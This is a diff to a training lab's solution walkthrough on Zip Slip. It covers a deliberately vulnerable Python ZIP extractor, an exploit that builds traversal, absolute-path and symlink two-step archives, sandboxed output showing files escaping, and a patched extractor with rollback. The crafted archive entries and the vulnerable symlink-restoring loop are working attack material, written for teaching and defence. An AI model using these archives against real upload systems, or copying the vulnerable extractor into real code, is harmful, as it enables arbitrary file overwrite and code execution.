@@ -3,7 +3,7 @@
 > **Spoiler warning.** This is the full answer. Try the hint in [LAB.md](LAB.md) first.
 > **Time to follow along:** 20–30 minutes.
 > **Where to run it:** any terminal with Python 3 (Linux, macOS, or `make lab-shell`). All commands run from
-> `cd modules/10-server-side/labs/zip-slip` unless a step says otherwise. Standard library only. There is **no server**: the exploit imports `extract()` from `vulnerable/` or `patched/` and calls it on a crafted archive inside a throwaway `/tmp/zipslip-*` sandbox, so nothing outside `/tmp` is touched.
+> `cd modules/10-server-side/labs/zip-slip` unless a step says otherwise. Standard library only. There is **no server**: the exploit imports `extract()` from `vulnerable/` or `patched/` and calls it on crafted archives inside a throwaway `/tmp/zipslip-*` sandbox, so nothing outside `/tmp` is touched. The exploit deletes the sandbox when it finishes; add `--keep` to leave it for inspection.
 
 ---
 
@@ -15,11 +15,14 @@
 for info in zf.infolist():
     target = os.path.join(dest, info.filename)          # BUG: no containment check
     ...
+    if stat.S_ISLNK(info.external_attr >> 16):             # BUG: symlink target unchecked
+        os.symlink(zf.read(info).decode(), target)
+        ...
     with zf.open(info) as src, open(target, "wb") as out:
         out.write(src.read())                            # BUG: unbounded size too
 ```
 
-`info.filename` comes straight from the archive, which the attacker made. An entry named `../../pwned_relative.txt` walks up out of `dest`; an entry named with an absolute path makes `os.path.join` discard `dest` entirely. The loop writes wherever the name points. It also reads each entry fully into memory (`src.read()`) with no size limit, so a tiny "zip bomb" can exhaust memory or disk. This is the **Zip Slip** pattern (Snyk, 2018), the archive version of path traversal (Lab 10.2).
+`info.filename` comes straight from the archive, which the attacker made. An entry named `../../pwned_relative.txt` walks up out of `dest`; an entry named with an absolute path makes `os.path.join` discard `dest` entirely. The loop writes wherever the name points. Like `unzip`, tar and many libraries, it also restores Unix symlinks, with whatever target the archive says, so a two-entry archive (`link -> /outside`, then `link/evil.txt`) writes through the link even though neither name contains `..`. It also reads each entry fully into memory (`src.read()`) with no size limit, so a tiny "zip bomb" can exhaust memory or disk. This is the **Zip Slip** pattern (Snyk, 2018), the archive version of path traversal (Lab 10.2).
 
 ## 2. Background you need
 
@@ -68,30 +71,67 @@ b'PK\x01\x02\x14\x03\x14\x00\x00\x00\x00\x00Y\xa4\x97]\x83\x16\xdc\x8c\x01\x00\x
 
 ### Step 2 — Run the exploit against the vulnerable extractor (LAB step 2)
 
+`--keep` leaves the sandbox on disk so you can look at it afterwards:
+
 ```bash
-python3 exploit/exploit.py vulnerable; echo "exit code: $?"
+python3 exploit/exploit.py vulnerable --keep; echo "exit code: $?"
 ```
 
 ```
-[*] archive entries: ['readme.txt', '../../pwned_relative.txt', '/tmp/zipslip-_xvndj4b/pwned_absolute.txt']
+[*] archive entries: ['readme.txt', '../../pwned_relative.txt', '/tmp/zipslip-4g9w03dz/pwned_absolute.txt']
 [*] extract() returned normally
-[+] file written outside destination: /tmp/zipslip-_xvndj4b/app/pwned_relative.txt
-[+] file written outside destination: /tmp/zipslip-_xvndj4b/pwned_absolute.txt
+[*] archive entries: ['link', 'link/pwned_symlink.txt']
+[*] extract() returned normally
+[+] file written outside destination: /tmp/zipslip-4g9w03dz/app/pwned_relative.txt
+[+] file written outside destination: /tmp/zipslip-4g9w03dz/pwned_absolute.txt
+[+] file written outside destination: /tmp/zipslip-4g9w03dz/outside/pwned_symlink.txt
 EXPLOIT SUCCEEDED
+[*] sandbox kept: /tmp/zipslip-4g9w03dz
 exit code: 0
 ```
 
-**Where did the files land?** The exploit builds this sandbox (the random suffix differs each run):
+The exploit tries two archives. `upload.zip` uses `../../` and an absolute name; `symlink.zip` is the two-step (step 5 takes it apart). All three escapes worked.
+
+**Where did the files land?** List the sandbox (use the path from *your* output; the random suffix differs each run), then delete it:
+
+```bash
+S=/tmp/zipslip-4g9w03dz
+find $S | sort
+ls -l $S/app/uploads/extracted2
+rm -rf $S
+```
+
+```
+/tmp/zipslip-4g9w03dz
+/tmp/zipslip-4g9w03dz/app
+/tmp/zipslip-4g9w03dz/app/pwned_relative.txt
+/tmp/zipslip-4g9w03dz/app/uploads
+/tmp/zipslip-4g9w03dz/app/uploads/extracted
+/tmp/zipslip-4g9w03dz/app/uploads/extracted/readme.txt
+/tmp/zipslip-4g9w03dz/app/uploads/extracted2
+/tmp/zipslip-4g9w03dz/app/uploads/extracted2/link
+/tmp/zipslip-4g9w03dz/outside
+/tmp/zipslip-4g9w03dz/outside/pwned_symlink.txt
+/tmp/zipslip-4g9w03dz/pwned_absolute.txt
+/tmp/zipslip-4g9w03dz/symlink.zip
+/tmp/zipslip-4g9w03dz/upload.zip
+total 0
+lrwxrwxrwx 1 root root 29 Dec 23 20:59 link -> /tmp/zipslip-4g9w03dz/outside
+```
 
 ```
  /tmp/zipslip-XXXX/
- ├── upload.zip
+ ├── upload.zip, symlink.zip
  ├── pwned_absolute.txt          <- entry "/tmp/zipslip-XXXX/pwned_absolute.txt": join() discarded dest
+ ├── outside/
+ │   └── pwned_symlink.txt       <- entry "link/pwned_symlink.txt", written through dest2/link
  └── app/
      ├── pwned_relative.txt      <- entry "../../pwned_relative.txt": up two levels from extracted/
      └── uploads/
-         └── extracted/          <- dest: the only place anything should be written
-             └── readme.txt
+         ├── extracted/          <- dest for upload.zip: the only place anything should be written
+         │   └── readme.txt
+         └── extracted2/         <- dest for symlink.zip
+             └── link -> /tmp/zipslip-XXXX/outside
 ```
 
 Under the hood:
@@ -102,6 +142,10 @@ Under the hood:
 
  os.path.join(".../app/uploads/extracted", "/tmp/zipslip-XXXX/pwned_absolute.txt")
      = "/tmp/zipslip-XXXX/pwned_absolute.txt"                 (absolute component resets the path)
+
+ os.path.join(".../extracted2", "link/pwned_symlink.txt")
+     = ".../extracted2/link/pwned_symlink.txt"               -> link is a symlink, so the OS writes
+                                                                /tmp/zipslip-XXXX/outside/pwned_symlink.txt
 ```
 
 In a real app `../../` reaches things like `~/.ssh/authorized_keys`, a cron file, a web-root script, or code that runs at the next deploy.
@@ -140,19 +184,21 @@ python3 exploit/exploit.py patched --legit; echo "exit code: $?"
 ```
 
 ```
-[*] archive entries: ['readme.txt', '../../pwned_relative.txt', '/tmp/zipslip-yitf0_2h/pwned_absolute.txt']
+[*] archive entries: ['readme.txt', '../../pwned_relative.txt', '/tmp/zipslip-y1qnqlxv/pwned_absolute.txt']
 [*] extract() refused the archive: UnsafeArchive: entry '../../pwned_relative.txt' escapes destination
+[*] archive entries: ['link', 'link/pwned_symlink.txt']
+[*] extract() refused the archive: UnsafeArchive: symlink entry 'link' refused
 EXPLOIT FAILED
 exit code: 1
 legit archive extracted: True
 exit code: 0
 ```
 
-**What it means:** the patched extractor validates *every* entry before writing *any*. It hit `../../pwned_relative.txt` second, raised `UnsafeArchive`, and wrote nothing, not even the innocent `readme.txt`. A hostile archive is rejected as a whole, not half-extracted. The `--legit` run extracts `docs/readme.txt` and `img/logo.svg` normally.
+**What it means:** the patched extractor validates *every* entry before writing *any*. It hit `../../pwned_relative.txt` second, raised `UnsafeArchive`, and wrote nothing, not even the innocent `readme.txt`. A hostile archive is rejected as a whole, not half-extracted. The symlink archive is refused on its first entry, because the patch reads the Unix mode bits and won't create links at all. The `--legit` run extracts `docs/readme.txt` and `img/logo.svg` normally.
 
-### Step 5 — The symlink two-step (Hint; stretch goal 1)
+### Step 5 — The symlink two-step, by hand (Hint)
 
-Build an archive whose first entry is a **symlink** `link -> <somewhere outside>` and whose second entry is `link/evil.txt`. Each name passes a naive check on its own. Run from a scratch directory, passing the lab path as an argument:
+The exploit's second archive, rebuilt by hand so you can watch it: the first entry is a **symlink** `link -> <somewhere outside>` and the second is `link/evil.txt`. Each name passes a naive check on its own. Run from a scratch directory, passing the lab path as an argument:
 
 ```bash
 mkdir -p /tmp/zsdemo && cd /tmp/zsdemo
@@ -170,24 +216,32 @@ with zipfile.ZipFile("sym.zip", "w") as z:
     z.writestr("link/evil.txt", "via symlink")
 for impl in ("vulnerable", "patched"):
     shutil.rmtree("dest", ignore_errors=True); os.makedirs("dest")
+    if os.path.exists("outside/evil.txt"): os.remove("outside/evil.txt")
     try:
         load(impl).extract("sym.zip", "dest"); print(impl, "symlink archive: extracted")
     except Exception as e:
         print(impl, "symlink archive:", type(e).__name__, e)
     print("   dest contents:", sorted(os.listdir("dest")), " outside/evil.txt exists:", os.path.exists("outside/evil.txt"))
+    if os.path.islink("dest/link"): print("   dest/link ->", os.readlink("dest/link"))
 EOF
 python3 demo.py "$OLDPWD"     # $OLDPWD = the lab directory you came from
 cd -
 ```
 
 ```
-vulnerable symlink archive: FileExistsError [Errno 17] File exists: 'dest/link'
-   dest contents: ['link']  outside/evil.txt exists: False
+vulnerable symlink archive: extracted
+   dest contents: ['link']  outside/evil.txt exists: True
+   dest/link -> /tmp/zsdemo/outside
 patched symlink archive: UnsafeArchive symlink entry 'link' refused
    dest contents: []  outside/evil.txt exists: False
 ```
 
-**What it means:** this particular vulnerable loop never *creates* symlinks (it writes `link` as an ordinary file containing the target path), so the two-step crashes instead of escaping. Extractors that restore symlinks (tar, `unzip`, many libraries) *are* vulnerable: entry 1 makes `dest/link -> /etc`, entry 2 writes through it to `/etc/...`. The patched code reads the Unix mode bits (`external_attr >> 16`) and refuses symlink entries outright, so it's safe whichever way the extractor would treat them.
+**What it means:** the vulnerable loop sees mode `0o120777` in `external_attr >> 16`, so it calls `os.symlink(<entry content>, dest/link)`, creating `dest/link -> /tmp/zsdemo/outside`. Entry 2's name, `link/evil.txt`, is inside `dest` as text, but `open("dest/link/evil.txt", "wb")` follows the link and writes `outside/evil.txt`. With `/etc` as the target, that's `/etc/evil.txt`. Note that a `..` check on names would pass both entries. The patched code reads the same mode bits and refuses symlink entries outright, before anything is written.
+
+```
+ entry 1  "link"            mode S_IFLNK, content "/tmp/zsdemo/outside"  -> dest/link -> /tmp/zsdemo/outside
+ entry 2  "link/evil.txt"   join(dest, name) = dest/link/evil.txt        -> kernel follows link -> outside/evil.txt
+```
 
 ### Step 6 — Zip bomb limits (stretch goal 3)
 
@@ -207,7 +261,7 @@ try:
     m.extract("bomb.zip", "dest")
 except m.UnsafeArchive as e:
     print("patched:", e)
-print("dest/big.bin left behind:", os.path.getsize("dest/big.bin"), "bytes")
+print("dest contents after the failure:", os.listdir("dest"))
 EOF
 python3 bomb.py "$OLDPWD"
 cd -
@@ -216,10 +270,10 @@ cd -
 ```
 bomb.zip on disk: 20499 bytes; declares 20971520 bytes
 patched: archive too large (possible zip bomb)
-dest/big.bin left behind: 10485760 bytes
+dest contents after the failure: []
 ```
 
-The limit is enforced on bytes *actually decompressed*, in 64 KiB chunks, so a header that lies about the size doesn't help an attacker. Notice the partial file left behind: size limits are checked during writing, not before, so a rejected bomb can leave a truncated file. That's why you extract into a fresh temp directory and delete it on failure (section 5).
+The limit is enforced on bytes *actually decompressed*, in 64 KiB chunks, so a header that lies about the size doesn't help an attacker. Size limits can only trip *during* writing, after `big.bin` has been created and 10 MiB written to it, so the patched extractor deletes every file it created in this call (the truncated one included) before re-raising. `dest` is left empty. (Earlier versions of this lab left a 10 MiB truncated `big.bin` behind, a reminder that "validate first" can't cover limits you only learn while decompressing.)
 
 ## 4. The exploit, explained line by line
 
@@ -238,7 +292,7 @@ Import `vulnerable/extract.py` or `patched/extract.py` by path, so one exploit t
 sandbox = tempfile.mkdtemp(prefix="zipslip-")
 dest = os.path.join(sandbox, "app", "uploads", "extracted")
 ```
-Everything happens in a fresh temp directory, with `dest` two levels deep so `../../` has somewhere harmless to land.
+Everything happens in a fresh temp directory, with `dest` two levels deep so `../../` has somewhere harmless to land. `main()` wraps the run in `try/finally` and `shutil.rmtree`s the sandbox afterwards (unless `--keep`), so repeated runs and `test.sh` leave nothing in `/tmp`.
 
 ```python
 with zipfile.ZipFile(archive, "w") as z:
@@ -246,14 +300,22 @@ with zipfile.ZipFile(archive, "w") as z:
     z.writestr("../../pwned_relative.txt", "written outside dest via ../")
     z.writestr(abs_target, "written outside dest via absolute path")
 ```
-The malicious archive: one innocent entry (real attacks hide among normal files), one relative traversal, one absolute path.
+The first malicious archive: one innocent entry (real attacks hide among normal files), one relative traversal, one absolute path.
+
+```python
+link = zipfile.ZipInfo("link")
+link.external_attr = 0o120777 << 16             # S_IFLNK | 0777: "this entry is a symlink"
+z.writestr(link, outside)                         # a symlink's content is its target
+z.writestr("link/pwned_symlink.txt", "written outside dest via a symlink")
+```
+The second archive, extracted into a separate `extracted2/`: the symlink two-step. The upper 16 bits of `external_attr` carry the Unix file mode; `0o120000` is `S_IFLNK`. ZIP stores a symlink's target as the entry's data.
 
 ```python
 try:
     mod.extract(archive, dest)
 except Exception as e:
     print(f"[*] extract() refused the archive: ...")
-escaped = [p for p in (rel_target, abs_target) if os.path.exists(p)]
+escaped = [p for p in (rel_target, abs_target, sym_target) if os.path.exists(p)]
 ```
 Call the extractor, tolerate it refusing, then check the **filesystem**: success means a file exists outside `dest`, regardless of what `extract()` returned.
 
@@ -289,18 +351,30 @@ Call the extractor, tolerate it refusing, then check the **filesystem**: success
 +            if stat.S_ISLNK(info.external_attr >> 16):
 +                raise UnsafeArchive(f"symlink entry {info.filename!r} refused")
 +            plan.append((info, _safe_target(dest_real, info.filename)))
-+        for info, target in plan:
-             ...
++        try:
++            for info, target in plan:
+                 ...
+-            if stat.S_ISLNK(info.external_attr >> 16):             # BUG: symlink target unchecked
+-                os.symlink(zf.read(info).decode(), target)
+-                ...
 -            with zf.open(info) as src, open(target, "wb") as out:
 -                out.write(src.read())                            # BUG: unbounded size too
-+            size = 0
-+            with zf.open(info) as src, open(target, "xb") as out:       # "x": never overwrite
-+                while chunk := src.read(65536):
-+                    size += len(chunk)
-+                    total += len(chunk)
-+                    if size > MAX_FILE or total > MAX_TOTAL:
-+                        raise UnsafeArchive("archive too large (possible zip bomb)")
-+                    out.write(chunk)
++                size = 0
++                with zf.open(info) as src, open(target, "xb") as out:   # "x": never overwrite
++                    written.append(target)       # created now; remove it too if we bail out below
++                    while chunk := src.read(65536):
++                        size += len(chunk)
++                        total += len(chunk)
++                        if size > MAX_FILE or total > MAX_TOTAL:
++                            raise UnsafeArchive("archive too large (possible zip bomb)")
++                        out.write(chunk)
++        except BaseException:
++            for path in written:                  # no partial or truncated files left behind
++                try:
++                    os.remove(path)
++                except OSError:
++                    pass
++            raise
 ```
 
 Why each change closes a hole:
@@ -308,14 +382,15 @@ Why each change closes a hole:
 1. **Name pre-checks** reject empty names, NUL bytes, backslashes (Windows separators that a later tool might honour), leading `/`, and drive letters (`C:`). Absolute names never reach `join`.
 2. **`realpath` + `commonpath` containment**, exactly as in Lab 10.2: compute where the OS would really write, then prove it's under `dest_real` component by component. `dest` itself is canonicalized first so both sides compare like with like.
 3. **Two passes: plan, then write.** All names are validated before the first byte hits disk, so a malicious archive is rejected atomically.
-4. **Symlink entries refused.** `external_attr >> 16` holds the Unix mode; `S_ISLNK` detects links. This closes the two-step escape for any extractor that would create them.
+4. **Symlink entries refused.** `external_attr >> 16` holds the Unix mode; `S_ISLNK` detects links. The patched extractor never calls `os.symlink`, and it rejects the archive rather than silently writing the link as a plain file, which closes the two-step escape.
 5. **Limits on entry count, per-file size and total size**, counted on decompressed bytes in chunks. The header's declared size can lie; the counter can't.
 6. **`open(target, "xb")`** fails if the file exists, so an archive can't overwrite something already in `dest` (or a file an earlier entry planted).
+7. **Roll back on failure.** A size limit can only trip mid-write, so on any exception the extractor deletes every file this call created, including the truncated one (step 6). Pre-existing files are never touched: a path is recorded only after `open(..., "xb")` has created it.
 
 **What it still does NOT cover:**
 - **What the content does.** A perfectly contained `.py`, `.htaccess`, or `.php` in a served or importable directory is still dangerous.
 - **Concurrency.** If another process writes into `dest` between validation and writing (for example, plants a symlink), the check can be raced. Extract into a fresh, private, empty temp directory, then move vetted files into place.
-- **Cleanup on failure.** A size-limit failure leaves a partial file (step 6), and entries already written stay. Delete the temp directory when `UnsafeArchive` is raised.
+- **Cleanup of directories.** The rollback deletes files, but directories created for them (`docs/`, `img/`) stay behind, empty. Extracting into a fresh temp directory and deleting the whole directory on failure is still the robust pattern.
 - **Other archive formats.** `tar` adds hard links, device files and setuid bits; use `tarfile` with `filter="data"`.
 - Simplest real-world fix for ZIP in Python: use `zipfile.extractall()` (which sanitizes names) plus your own size limits.
 
@@ -330,33 +405,39 @@ Real output:
 
 ```
 == exploit vs vulnerable ==
-[*] archive entries: ['readme.txt', '../../pwned_relative.txt', '/tmp/zipslip-ocn7h18p/pwned_absolute.txt']
+[*] archive entries: ['readme.txt', '../../pwned_relative.txt', '/tmp/zipslip-qg5n486t/pwned_absolute.txt']
 [*] extract() returned normally
-[+] file written outside destination: /tmp/zipslip-ocn7h18p/app/pwned_relative.txt
-[+] file written outside destination: /tmp/zipslip-ocn7h18p/pwned_absolute.txt
+[*] archive entries: ['link', 'link/pwned_symlink.txt']
+[*] extract() returned normally
+[+] file written outside destination: /tmp/zipslip-qg5n486t/app/pwned_relative.txt
+[+] file written outside destination: /tmp/zipslip-qg5n486t/pwned_absolute.txt
+[+] file written outside destination: /tmp/zipslip-qg5n486t/outside/pwned_symlink.txt
 EXPLOIT SUCCEEDED
 == exploit vs patched ==
-[*] archive entries: ['readme.txt', '../../pwned_relative.txt', '/tmp/zipslip-8lsil2wb/pwned_absolute.txt']
+[*] archive entries: ['readme.txt', '../../pwned_relative.txt', '/tmp/zipslip-ctk1vg_x/pwned_absolute.txt']
 [*] extract() refused the archive: UnsafeArchive: entry '../../pwned_relative.txt' escapes destination
+[*] archive entries: ['link', 'link/pwned_symlink.txt']
+[*] extract() refused the archive: UnsafeArchive: symlink entry 'link' refused
 EXPLOIT FAILED
 == functional check vs patched ==
 legit archive extracted: True
 PASS
 ```
 
-Clean up the demo files when you're done: `rm -rf /tmp/zsdemo /tmp/evil.zip /tmp/zipslip-*`.
+The exploit cleans up its own sandboxes. Clean up the demo files from steps 1, 3, 5 and 6 when you're done: `rm -rf /tmp/zsdemo /tmp/evil.zip`.
 
 ## 7. If you're stuck / common mistakes
 
 | Symptom | Cause | Fix |
 |---|---|---|
 | `python3 exploit/exploit.py` crashes with `IndexError` | No implementation argument. | Run `python3 exploit/exploit.py vulnerable` or `... patched`. |
-| You can't find the escaped files | They're inside the random `/tmp/zipslip-XXXX/` sandbox printed by the exploit, not in the lab directory. | Look at the paths on the `[+] file written outside destination` lines. |
+| You can't find the escaped files | The exploit deletes its `/tmp/zipslip-XXXX/` sandbox when it finishes. | Run with `--keep`, then look at the paths on the `[+] file written outside destination` lines (step 2). |
 | `zipfile.extractall()` "isn't vulnerable" when you try it | Correct: it sanitizes names. | The bug is in the hand-rolled loop. Use `vulnerable/extract.py`'s `extract()`, or test `tarfile` on Python < 3.12 without `filter=`. |
 | Your patch with `target.startswith(dest)` passes `test.sh` | The test has no sibling-directory case like `extracted-old/`. | Use `commonpath`; `startswith` is still wrong (Lab 10.2). |
 | Your patch writes `readme.txt` before rejecting the archive | You validate inside the write loop. | Validate all entries first (build a plan), then write. |
 | `FileExistsError` from the patched extractor on a re-run | `open(..., "xb")` refuses to overwrite. | Expected; extract into a new empty directory each time. |
-| Many `/tmp/zipslip-*` directories pile up | The exploit doesn't delete its sandbox. | `rm -rf /tmp/zipslip-*` when done. |
+| A `/tmp/zipslip-*` directory is left behind | You ran with `--keep`. | `rm -rf` that directory when you're done looking. |
+| Your own extractor's symlink test "passes" but nothing escapes | It writes the link entry as a regular file instead of calling `os.symlink`, so there's no link to follow. | That's not a fix, just luck; refuse symlink entries explicitly so the archive is rejected. |
 
 ## 8. Check your understanding
 
@@ -380,7 +461,7 @@ Entry 1 is a symlink `link -> /etc`; its name `link` is harmless. Entry 2 is `li
 `file_size` is a field in the archive, written by the attacker, and it can lie. The only trustworthy number is how many bytes the decompressor actually produced, so the patch counts chunk by chunk and stops once a limit is crossed.
 </details>
 
-5. The patched extractor rejected a bomb but left a 10 MiB partial file. How would you handle that in a real upload pipeline?
+5. The patched extractor deletes the files it created when a size limit trips. Why isn't that enough on its own in a real upload pipeline, and what would you do?
 <details><summary>Answer</summary>
-Extract into a fresh, private temporary directory; on any `UnsafeArchive` (or other error), delete the whole directory; only after a fully successful extraction, scan/validate the files and move them into their final location.
+The rollback only covers files this call created; directories stay, a crash or `kill -9` mid-extraction skips the rollback, and anything reading `dest` concurrently may already have seen the partial files. Extract into a fresh, private temporary directory; on any `UnsafeArchive` (or other error), delete the whole directory; only after a fully successful extraction, scan/validate the files and move them into their final location.
 </details>
